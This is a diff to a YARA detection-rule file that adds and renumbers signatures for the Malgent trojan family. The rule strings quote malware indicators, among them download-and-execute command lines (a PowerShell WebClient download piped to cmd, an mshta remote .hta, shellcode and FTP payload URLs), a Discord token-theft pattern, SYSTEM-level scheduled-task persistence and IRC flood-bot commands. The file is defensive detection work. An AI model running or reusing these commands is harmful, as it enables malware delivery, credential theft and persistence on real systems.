@@ -1751,6 +1751,75 @@ rule Trojan_Win32_Malgent_2147976556_35
         threshold = "6"
         strings_accuracy = "High"
     strings:
+        $x_3_1 = "http://177.202.71.29:8000/shellc.bin" ascii //weight: 3
+        $x_2_2 = "/home/karima/defender_bypass_with_sliver/stager.nim" ascii //weight: 2
+        $x_1_3 = "DownloadExecute" ascii //weight: 1
+    condition:
+        (filesize < 20MB) and
+        (all of ($x*))
+}
+
+rule Trojan_Win32_Malgent_2147976556_36
+{
+    meta:
+        author = "defender2yara"
+        detection_name = "Trojan:Win32/Malgent!atmn"
+        threat_id = "2147976556"
+        type = "Trojan"
+        platform = "Win32: Windows 32-bit platform"
+        family = "Malgent"
+        severity = "Critical"
+        info = "atmn: an internal category used to refer to some threats"
+        signature_type = "SIGNATURE_TYPE_PEHSTR"
+        threshold = "8"
+        strings_accuracy = "High"
+    strings:
+        $x_3_1 = "dQw4w9WgXcQ:[^\"]*" ascii //weight: 3
+        $x_2_2 = "\\discordcanary\\Local Storage\\leveldb\\" ascii //weight: 2
+        $x_2_3 = "\\discordptb\\Local Storage\\leveldb\\" ascii //weight: 2
+        $x_1_4 = "encrypted_key" ascii //weight: 1
+    condition:
+        (filesize < 20MB) and
+        (all of ($x*))
+}
+
+rule Trojan_Win32_Malgent_2147976556_37
+{
+    meta:
+        author = "defender2yara"
+        detection_name = "Trojan:Win32/Malgent!atmn"
+        threat_id = "2147976556"
+        type = "Trojan"
+        platform = "Win32: Windows 32-bit platform"
+        family = "Malgent"
+        severity = "Critical"
+        info = "atmn: an internal category used to refer to some threats"
+        signature_type = "SIGNATURE_TYPE_PEHSTR"
+        threshold = "5"
+        strings_accuracy = "High"
+    strings:
+        $x_3_1 = "mshta.exe https://trusteer.ink/rapport/02.hta" ascii //weight: 3
+        $x_2_2 = "\\\\?\\globalroot\\systemroot\\system32\\secur32.AcquireCredentialsHandleA" ascii //weight: 2
+    condition:
+        (filesize < 20MB) and
+        (all of ($x*))
+}
+
+rule Trojan_Win32_Malgent_2147976556_38
+{
+    meta:
+        author = "defender2yara"
+        detection_name = "Trojan:Win32/Malgent!atmn"
+        threat_id = "2147976556"
+        type = "Trojan"
+        platform = "Win32: Windows 32-bit platform"
+        family = "Malgent"
+        severity = "Critical"
+        info = "atmn: an internal category used to refer to some threats"
+        signature_type = "SIGNATURE_TYPE_PEHSTR"
+        threshold = "6"
+        strings_accuracy = "High"
+    strings:
         $x_2_1 = "WinFrameNetworkHost.dll" wide //weight: 2
         $x_2_2 = "krig-miner.exe" ascii //weight: 2
         $x_1_3 = ".?AUDriverError@intel@krig@@" ascii //weight: 1
@@ -1760,7 +1829,58 @@ rule Trojan_Win32_Malgent_2147976556_35
         (all of ($x*))
 }
 
-rule Trojan_Win32_Malgent_2147976556_36
+rule Trojan_Win32_Malgent_2147976556_39
+{
+    meta:
+        author = "defender2yara"
+        detection_name = "Trojan:Win32/Malgent!atmn"
+        threat_id = "2147976556"
+        type = "Trojan"
+        platform = "Win32: Windows 32-bit platform"
+        family = "Malgent"
+        severity = "Critical"
+        info = "atmn: an internal category used to refer to some threats"
+        signature_type = "SIGNATURE_TYPE_PEHSTR"
+        threshold = "8"
+        strings_accuracy = "High"
+    strings:
+        $x_3_1 = "pumpRemoteToVpsNimAsyncContinue" ascii //weight: 3
+        $x_3_2 = "startSocksNimAsyncContinue" ascii //weight: 3
+        $x_2_3 = "handleFramesNimAsyncContinue" ascii //weight: 2
+        $x_2_4 = "@Frame payload too large (>16MB-1)" ascii //weight: 2
+    condition:
+        (filesize < 20MB) and
+        (
+            ((2 of ($x_3_*) and 1 of ($x_2_*))) or
+            (all of ($x*))
+        )
+}
+
+rule Trojan_Win32_Malgent_2147976556_40
+{
+    meta:
+        author = "defender2yara"
+        detection_name = "Trojan:Win32/Malgent!atmn"
+        threat_id = "2147976556"
+        type = "Trojan"
+        platform = "Win32: Windows 32-bit platform"
+        family = "Malgent"
+        severity = "Critical"
+        info = "atmn: an internal category used to refer to some threats"
+        signature_type = "SIGNATURE_TYPE_PEHSTR"
+        threshold = "9"
+        strings_accuracy = "High"
+    strings:
+        $x_3_1 = "C6/clientWin/cmd.Executeshellcode" ascii //weight: 3
+        $x_2_2 = "C6/clientWin/cmd.injectWithDelay" ascii //weight: 2
+        $x_2_3 = "C6/clientWin/cmd.ExecuteCommand" ascii //weight: 2
+        $x_2_4 = "C6/clientWin/cmd.uploadFile" ascii //weight: 2
+    condition:
+        (filesize < 20MB) and
+        (all of ($x*))
+}
+
+rule Trojan_Win32_Malgent_2147976556_41
 {
     meta:
         author = "defender2yara"
@@ -1785,7 +1905,7 @@ rule Trojan_Win32_Malgent_2147976556_36
         (all of ($x*))
 }
 
-rule Trojan_Win32_Malgent_2147976556_37
+rule Trojan_Win32_Malgent_2147976556_42
 {
     meta:
         author = "defender2yara"
@@ -1809,7 +1929,7 @@ rule Trojan_Win32_Malgent_2147976556_37
         (all of ($x*))
 }
 
-rule Trojan_Win32_Malgent_2147976556_38
+rule Trojan_Win32_Malgent_2147976556_43
 {
     meta:
         author = "defender2yara"
@@ -1835,7 +1955,60 @@ rule Trojan_Win32_Malgent_2147976556_38
         (all of ($x*))
 }
 
-rule Trojan_Win32_Malgent_2147976556_39
+rule Trojan_Win32_Malgent_2147976556_44
+{
+    meta:
+        author = "defender2yara"
+        detection_name = "Trojan:Win32/Malgent!atmn"
+        threat_id = "2147976556"
+        type = "Trojan"
+        platform = "Win32: Windows 32-bit platform"
+        family = "Malgent"
+        severity = "Critical"
+        info = "atmn: an internal category used to refer to some threats"
+        signature_type = "SIGNATURE_TYPE_PEHSTR"
+        threshold = "17"
+        strings_accuracy = "High"
+    strings:
+        $x_3_1 = "lxmcsm.exe" ascii //weight: 3
+        $x_3_2 = "lxm_run_done.flag" ascii //weight: 3
+        $x_3_3 = "Run key already written before, skip" ascii //weight: 3
+        $x_2_4 = "DelayedRunKeyThread create failed" ascii //weight: 2
+        $x_2_5 = "Mutex exists, exit" ascii //weight: 2
+        $x_2_6 = "Copy CreateProcess failed: %lu" ascii //weight: 2
+        $x_2_7 = "lxm.log" ascii //weight: 2
+    condition:
+        (filesize < 20MB) and
+        (all of ($x*))
+}
+
+rule Trojan_Win32_Malgent_2147976556_45
+{
+    meta:
+        author = "defender2yara"
+        detection_name = "Trojan:Win32/Malgent!atmn"
+        threat_id = "2147976556"
+        type = "Trojan"
+        platform = "Win32: Windows 32-bit platform"
+        family = "Malgent"
+        severity = "Critical"
+        info = "atmn: an internal category used to refer to some threats"
+        signature_type = "SIGNATURE_TYPE_PEHSTR"
+        threshold = "13"
+        strings_accuracy = "High"
+    strings:
+        $x_3_1 = "ftp://ftp.vietnam852.com/down.exe" ascii //weight: 3
+        $x_2_2 = "MicrosoftEdgeUpdate_mutex" ascii //weight: 2
+        $x_2_3 = "C:\\Users\\Public\\MicrosoftEdgeUpdate" ascii //weight: 2
+        $x_2_4 = "cmd /c curl -s -u 123:123 -o " ascii //weight: 2
+        $x_2_5 = " /sc HOURLY /mo 1 /f" ascii //weight: 2
+        $x_2_6 = " /ru SYSTEM /rl HIGHEST" ascii //weight: 2
+    condition:
+        (filesize < 20MB) and
+        (all of ($x*))
+}
+
+rule Trojan_Win32_Malgent_2147976556_46
 {
     meta:
         author = "defender2yara"
@@ -1859,7 +2032,7 @@ rule Trojan_Win32_Malgent_2147976556_39
         (all of ($x*))
 }
 
-rule Trojan_Win32_Malgent_2147976556_40
+rule Trojan_Win32_Malgent_2147976556_47
 {
     meta:
         author = "defender2yara"
@@ -1884,7 +2057,7 @@ rule Trojan_Win32_Malgent_2147976556_40
         (all of ($x*))
 }
 
-rule Trojan_Win32_Malgent_2147976556_41
+rule Trojan_Win32_Malgent_2147976556_48
 {
     meta:
         author = "defender2yara"
@@ -1911,7 +2084,7 @@ rule Trojan_Win32_Malgent_2147976556_41
         (all of ($x*))
 }
 
-rule Trojan_Win32_Malgent_2147976556_42
+rule Trojan_Win32_Malgent_2147976556_49
 {
     meta:
         author = "defender2yara"
@@ -1938,7 +2111,7 @@ rule Trojan_Win32_Malgent_2147976556_42
         (all of ($x*))
 }
 
-rule Trojan_Win32_Malgent_2147976556_43
+rule Trojan_Win32_Malgent_2147976556_50
 {
     meta:
         author = "defender2yara"
@@ -1965,7 +2138,7 @@ rule Trojan_Win32_Malgent_2147976556_43
         (all of ($x*))
 }
 
-rule Trojan_Win32_Malgent_2147976556_44
+rule Trojan_Win32_Malgent_2147976556_51
 {
     meta:
         author = "defender2yara"
@@ -1988,7 +2161,33 @@ rule Trojan_Win32_Malgent_2147976556_44
         (all of ($x*))
 }
 
-rule Trojan_Win32_Malgent_2147976556_45
+rule Trojan_Win32_Malgent_2147976556_52
+{
+    meta:
+        author = "defender2yara"
+        detection_name = "Trojan:Win32/Malgent!atmn"
+        threat_id = "2147976556"
+        type = "Trojan"
+        platform = "Win32: Windows 32-bit platform"
+        family = "Malgent"
+        severity = "Critical"
+        info = "atmn: an internal category used to refer to some threats"
+        signature_type = "SIGNATURE_TYPE_PEHSTR"
+        threshold = "15"
+        strings_accuracy = "High"
+    strings:
+        $x_2_1 = "=== DWM Payload Loaded (PID %lu) ===" ascii //weight: 2
+        $x_2_2 = "HOOK: WdaValidator installed @ 0x%p" ascii //weight: 2
+        $x_3_3 = "WDA_DISPATCH: BLOCKED 0x11 (#%d)" ascii //weight: 3
+        $x_3_4 = "WDA_BYPASS: APPLIED %d patches" ascii //weight: 3
+        $x_2_5 = "WDA_BYPASS: FinalCapture succeeded!" ascii //weight: 2
+        $x_3_6 = "STEALTH: PE headers wiped (%p)" ascii //weight: 3
+    condition:
+        (filesize < 20MB) and
+        (all of ($x*))
+}
+
+rule Trojan_Win32_Malgent_2147976556_53
 {
     meta:
         author = "defender2yara"
@@ -2014,7 +2213,7 @@ rule Trojan_Win32_Malgent_2147976556_45
         (all of ($x*))
 }
 
-rule Trojan_Win32_Malgent_2147976556_46
+rule Trojan_Win32_Malgent_2147976556_54
 {
     meta:
         author = "defender2yara"
@@ -2037,7 +2236,32 @@ rule Trojan_Win32_Malgent_2147976556_46
         (all of ($x*))
 }
 
-rule Trojan_Win32_Malgent_2147976556_47
+rule Trojan_Win32_Malgent_2147976556_55
+{
+    meta:
+        author = "defender2yara"
+        detection_name = "Trojan:Win32/Malgent!atmn"
+        threat_id = "2147976556"
+        type = "Trojan"
+        platform = "Win32: Windows 32-bit platform"
+        family = "Malgent"
+        severity = "Critical"
+        info = "atmn: an internal category used to refer to some threats"
+        signature_type = "SIGNATURE_TYPE_PEHSTR"
+        threshold = "13"
+        strings_accuracy = "High"
+    strings:
+        $x_2_1 = "download <url> <destination> <action0/1>" ascii //weight: 2
+        $x_2_2 = "execute <visibility> <file> [parameters]" ascii //weight: 2
+        $x_3_3 = "udp <host> <# of packets> <packet size> <delay> [port]" ascii //weight: 3
+        $x_3_4 = "SYN flooding [%s:%s] for %s seconds" ascii //weight: 3
+        $x_3_5 = "PRIVMSG %s :finished sending packets to %s." ascii //weight: 3
+    condition:
+        (filesize < 20MB) and
+        (all of ($x*))
+}
+
+rule Trojan_Win32_Malgent_2147976556_56
 {
     meta:
         author = "defender2yara"
@@ -2069,7 +2293,7 @@ rule Trojan_Win32_Malgent_2147976556_47
         (all of ($x*))
 }
 
-rule Trojan_Win32_Malgent_2147976556_48
+rule Trojan_Win32_Malgent_2147976556_57
 {
     meta:
         author = "defender2yara"
@@ -2095,7 +2319,7 @@ rule Trojan_Win32_Malgent_2147976556_48
         (all of ($x*))
 }
 
-rule Trojan_Win32_Malgent_2147976556_49
+rule Trojan_Win32_Malgent_2147976556_58
 {
     meta:
         author = "defender2yara"
@@ -2121,7 +2345,30 @@ rule Trojan_Win32_Malgent_2147976556_49
         (all of ($x*))
 }
 
-rule Trojan_Win32_Malgent_2147976556_50
+rule Trojan_Win32_Malgent_2147976556_59
+{
+    meta:
+        author = "defender2yara"
+        detection_name = "Trojan:Win32/Malgent!atmn"
+        threat_id = "2147976556"
+        type = "Trojan"
+        platform = "Win32: Windows 32-bit platform"
+        family = "Malgent"
+        severity = "Critical"
+        info = "atmn: an internal category used to refer to some threats"
+        signature_type = "SIGNATURE_TYPE_PEHSTR"
+        threshold = "9"
+        strings_accuracy = "High"
+    strings:
+        $x_3_1 = "cmd.exe /c \"powershell -command \"& { (New-Object System.Net.WebClient)" ascii //weight: 3
+        $x_3_2 = "DownloadFile('https://gop2p.hb.ru-msk.vkcs.cloud/x', '%UserProfile%\\AppData\\Local\\x')" ascii //weight: 3
+        $x_3_3 = "\"&&type %UserProfile%\\AppData\\Local\\x|cmd&&del %UserProfile%\\AppData\\Local\\x\"" ascii //weight: 3
+    condition:
+        (filesize < 20MB) and
+        (all of ($x*))
+}
+
+rule Trojan_Win32_Malgent_2147976556_60
 {
     meta:
         author = "defender2yara"
@@ -2149,7 +2396,7 @@ rule Trojan_Win32_Malgent_2147976556_50
         (all of ($x*))
 }
 
-rule Trojan_Win32_Malgent_2147976556_51
+rule Trojan_Win32_Malgent_2147976556_61
 {
     meta:
         author = "defender2yara"
@@ -2174,7 +2421,7 @@ rule Trojan_Win32_Malgent_2147976556_51
         (all of ($x*))
 }
 
-rule Trojan_Win32_Malgent_2147976556_52
+rule Trojan_Win32_Malgent_2147976556_62
 {
     meta:
         author = "defender2yara"
@@ -2196,7 +2443,7 @@ rule Trojan_Win32_Malgent_2147976556_52
         (all of ($x*))
 }
 
-rule Trojan_Win32_Malgent_2147976556_53
+rule Trojan_Win32_Malgent_2147976556_63
 {
     meta:
         author = "defender2yara"
@@ -2228,7 +2475,7 @@ rule Trojan_Win32_Malgent_2147976556_53
         (all of ($x*))
 }
 
-rule Trojan_Win32_Malgent_2147976556_54
+rule Trojan_Win32_Malgent_2147976556_64
 {
     meta:
         author = "defender2yara"
@@ -2255,7 +2502,7 @@ rule Trojan_Win32_Malgent_2147976556_54
         (all of ($x*))
 }
 
-rule Trojan_Win32_Malgent_2147976556_55
+rule Trojan_Win32_Malgent_2147976556_65
 {
     meta:
         author = "defender2yara"
@@ -2279,7 +2526,7 @@ rule Trojan_Win32_Malgent_2147976556_55
         (all of ($x*))
 }
 
-rule Trojan_Win32_Malgent_2147976556_56
+rule Trojan_Win32_Malgent_2147976556_66
 {
     meta:
         author = "defender2yara"
@@ -2307,7 +2554,7 @@ rule Trojan_Win32_Malgent_2147976556_56
         (all of ($x*))
 }
 
-rule Trojan_Win32_Malgent_2147976556_57
+rule Trojan_Win32_Malgent_2147976556_67
 {
     meta:
         author = "defender2yara"
@@ -2334,7 +2581,7 @@ rule Trojan_Win32_Malgent_2147976556_57
         (all of ($x*))
 }
 
-rule Trojan_Win32_Malgent_2147976556_58
+rule Trojan_Win32_Malgent_2147976556_68
 {
     meta:
         author = "defender2yara"
@@ -2359,7 +2606,7 @@ rule Trojan_Win32_Malgent_2147976556_58
         (all of ($x*))
 }
 
-rule Trojan_Win32_Malgent_2147976556_59
+rule Trojan_Win32_Malgent_2147976556_69
 {
     meta:
         author = "defender2yara"
@@ -2383,7 +2630,7 @@ rule Trojan_Win32_Malgent_2147976556_59
         (all of ($x*))
 }
 
-rule Trojan_Win32_Malgent_2147976556_60
+rule Trojan_Win32_Malgent_2147976556_70
 {
     meta:
         author = "defender2yara"
@@ -2410,7 +2657,7 @@ rule Trojan_Win32_Malgent_2147976556_60
         (all of ($x*))
 }
 
-rule Trojan_Win32_Malgent_2147976556_61
+rule Trojan_Win32_Malgent_2147976556_71
 {
     meta:
         author = "defender2yara"
@@ -2438,7 +2685,7 @@ rule Trojan_Win32_Malgent_2147976556_61
         (all of ($x*))
 }
 
-rule Trojan_Win32_Malgent_2147976556_62
+rule Trojan_Win32_Malgent_2147976556_72
 {
     meta:
         author = "defender2yara"
@@ -2467,7 +2714,7 @@ rule Trojan_Win32_Malgent_2147976556_62
         (all of ($x*))
 }
 
-rule Trojan_Win32_Malgent_2147976556_63
+rule Trojan_Win32_Malgent_2147976556_73
 {
     meta:
         author = "defender2yara"
@@ -2499,7 +2746,7 @@ rule Trojan_Win32_Malgent_2147976556_63
         (all of ($x*))
 }
 
-rule Trojan_Win32_Malgent_2147976556_64
+rule Trojan_Win32_Malgent_2147976556_74
 {
     meta:
         author = "defender2yara"
@@ -2526,7 +2773,7 @@ rule Trojan_Win32_Malgent_2147976556_64
         (all of ($x*))
 }
 
-rule Trojan_Win32_Malgent_2147976556_65
+rule Trojan_Win32_Malgent_2147976556_75
 {
     meta:
         author = "defender2yara"
@@ -2552,7 +2799,7 @@ rule Trojan_Win32_Malgent_2147976556_65
         (all of ($x*))
 }
 
-rule Trojan_Win32_Malgent_2147976556_66
+rule Trojan_Win32_Malgent_2147976556_76
 {
     meta:
         author = "defender2yara"
@@ -2581,7 +2828,7 @@ rule Trojan_Win32_Malgent_2147976556_66
         (all of ($x*))
 }
 
-rule Trojan_Win32_Malgent_2147976556_67
+rule Trojan_Win32_Malgent_2147976556_77
 {
     meta:
         author = "defender2yara"
@@ -2605,7 +2852,7 @@ rule Trojan_Win32_Malgent_2147976556_67
         (all of ($x*))
 }
 
-rule Trojan_Win32_Malgent_2147976556_68
+rule Trojan_Win32_Malgent_2147976556_78
 {
     meta:
         author = "defender2yara"
@@ -2635,7 +2882,7 @@ rule Trojan_Win32_Malgent_2147976556_68
         (all of ($x*))
 }
 
-rule Trojan_Win32_Malgent_2147976556_69
+rule Trojan_Win32_Malgent_2147976556_79
 {
     meta:
         author = "defender2yara"
@@ -2660,7 +2907,7 @@ rule Trojan_Win32_Malgent_2147976556_69
         (3 of ($x*))
 }
 
-rule Trojan_Win32_Malgent_2147976556_70
+rule Trojan_Win32_Malgent_2147976556_80
 {
     meta:
         author = "defender2yara"
@@ -2689,7 +2936,7 @@ rule Trojan_Win32_Malgent_2147976556_70
         (all of ($x*))
 }
 
-rule Trojan_Win32_Malgent_2147976556_71
+rule Trojan_Win32_Malgent_2147976556_81
 {
     meta:
         author = "defender2yara"
@@ -2715,7 +2962,7 @@ rule Trojan_Win32_Malgent_2147976556_71
         (all of ($x*))
 }
 
-rule Trojan_Win32_Malgent_2147976556_72
+rule Trojan_Win32_Malgent_2147976556_82
 {
     meta:
         author = "defender2yara"
@@ -2742,7 +2989,37 @@ rule Trojan_Win32_Malgent_2147976556_72
         (all of ($x*))
 }
 
-rule Trojan_Win32_Malgent_2147976556_73
+rule Trojan_Win32_Malgent_2147976556_83
+{
+    meta:
+        author = "defender2yara"
+        detection_name = "Trojan:Win32/Malgent!atmn"
+        threat_id = "2147976556"
+        type = "Trojan"
+        platform = "Win32: Windows 32-bit platform"
+        family = "Malgent"
+        severity = "Critical"
+        info = "atmn: an internal category used to refer to some threats"
+        signature_type = "SIGNATURE_TYPE_PEHSTR_EXT"
+        threshold = "19"
+        strings_accuracy = "High"
+    strings:
+        $x_3_1 = "Enter administrator password to restore control:" wide //weight: 3
+        $x_3_2 = "CursorLock" ascii //weight: 3
+        $x_2_3 = "LowLevelHookProc" ascii //weight: 2
+        $x_2_4 = "LowLevelKeyboardHook" ascii //weight: 2
+        $x_2_5 = "EnsurePersistence" ascii //weight: 2
+        $x_2_6 = "EnsureRunKey" ascii //weight: 2
+        $x_2_7 = "/Create /F /SC ONLOGON /RL LIMITED /TN" wide //weight: 2
+        $x_1_8 = "freezeMode" ascii //weight: 1
+        $x_1_9 = "freezeX" ascii //weight: 1
+        $x_1_10 = "freezeY" ascii //weight: 1
+    condition:
+        (filesize < 20MB) and
+        (all of ($x*))
+}
+
+rule Trojan_Win32_Malgent_2147976556_84
 {
     meta:
         author = "defender2yara"
@@ -2767,7 +3044,7 @@ rule Trojan_Win32_Malgent_2147976556_73
         (all of ($x*))
 }
 
-rule Trojan_Win32_Malgent_2147976556_74
+rule Trojan_Win32_Malgent_2147976556_85
 {
     meta:
         author = "defender2yara"
